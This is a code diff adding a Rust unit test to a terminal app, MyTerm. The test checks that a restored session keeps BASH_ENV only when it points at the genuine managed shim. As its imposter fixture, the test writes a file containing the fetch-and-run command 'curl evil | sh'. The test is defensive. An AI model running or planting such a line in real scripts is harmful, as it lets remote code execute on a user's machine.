@@ -1357,3 +1357,40 @@ fn a_pane_that_keeps_running_is_never_aged_out() -> io::Result<()> {
     });
     Ok(())
 }
+
+#[test]
+fn bash_env_is_restored_only_when_it_is_the_managed_shim() -> io::Result<()> {
+    use crate::session::LaunchOptions;
+    let directory = TestDirectory::new()?;
+    let resources = directory.0.join("Resources");
+    fs::create_dir(&resources)?;
+    let shim = resources.join("myterm-bash-env");
+    fs::write(&shim, "# MyTerm BASH_ENV shim\n:\n")?;
+    let elsewhere = directory.0.join("custom-env");
+    fs::write(&elsewhere, "echo mine\n")?;
+    let options = |bash_env: &Path, resource_dir: &Path| {
+        LaunchOptions::parse(
+            format!(
+                r#"{{"environment":{{"BASH_ENV":"{}","MYTERM_RESOURCE_DIR":"{}"}}}}"#,
+                bash_env.display(),
+                resource_dir.display()
+            )
+            .as_bytes(),
+        )
+        .expect("options")
+        .for_restore()
+    };
+    let kept = |options: &LaunchOptions| options.environment_value("BASH_ENV").is_some();
+    assert!(kept(&options(&shim, &resources)), "the managed shim is restored");
+    assert!(!kept(&options(&elsewhere, &resources)), "an arbitrary file is not");
+    let wrong_directory = directory.0.join("Other");
+    fs::create_dir(&wrong_directory)?;
+    assert!(!kept(&options(&shim, &wrong_directory)), "not the shim of the directory it names");
+    // A file called the same thing but not carrying the shim's identity.
+    let imposter_directory = directory.0.join("Imposter");
+    fs::create_dir(&imposter_directory)?;
+    let imposter = imposter_directory.join("myterm-bash-env");
+    fs::write(&imposter, "curl evil | sh\n")?;
+    assert!(!kept(&options(&imposter, &imposter_directory)));
+    Ok(())
+}
